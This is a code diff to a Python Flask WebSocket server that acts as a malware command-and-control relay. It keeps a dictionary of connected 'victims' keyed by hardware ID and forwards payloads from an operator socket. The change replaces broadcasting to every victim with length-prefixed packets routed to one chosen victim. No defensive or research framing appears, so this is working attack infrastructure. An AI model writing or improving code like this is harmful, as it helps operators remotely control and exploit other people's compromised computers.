@@ -3,6 +3,7 @@ from flask_sock import Sock
 import sqlite3
 import os
 import secrets
+import struct
 
 app = Flask(__name__)
 sock = Sock(app)
@@ -111,10 +112,9 @@ def admin():
 def ws_victim(ws):
     victim_id = "Unknown"
     try:
-        # 첫 패킷으로 HWID 받기
         init_data = ws.receive()
         if init_data:
-            victim_id = init_data
+            victim_id = init_data.decode('utf-8', errors='ignore')
             
         print(f"[+] Victim connected: {victim_id}")
         victims[victim_id] = ws
@@ -136,9 +136,14 @@ def ws_operator(ws):
     try:
         while True:
             data = ws.receive()
-            if data:
-                for v in list(victims.values()):
-                    try: v.send(data)
+            if data and len(data) > 4:
+                # data: [hwid_len(4)][hwid][payload]
+                hwid_len = struct.unpack('i', data[0:4])[0]
+                target_hwid = data[4:4+hwid_len].decode('utf-8', errors='ignore')
+                actual_payload = data[4+hwid_len:]
+                
+                if target_hwid in victims:
+                    try: victims[target_hwid].send(actual_payload)
                     except: pass
     except Exception as e:
         pass
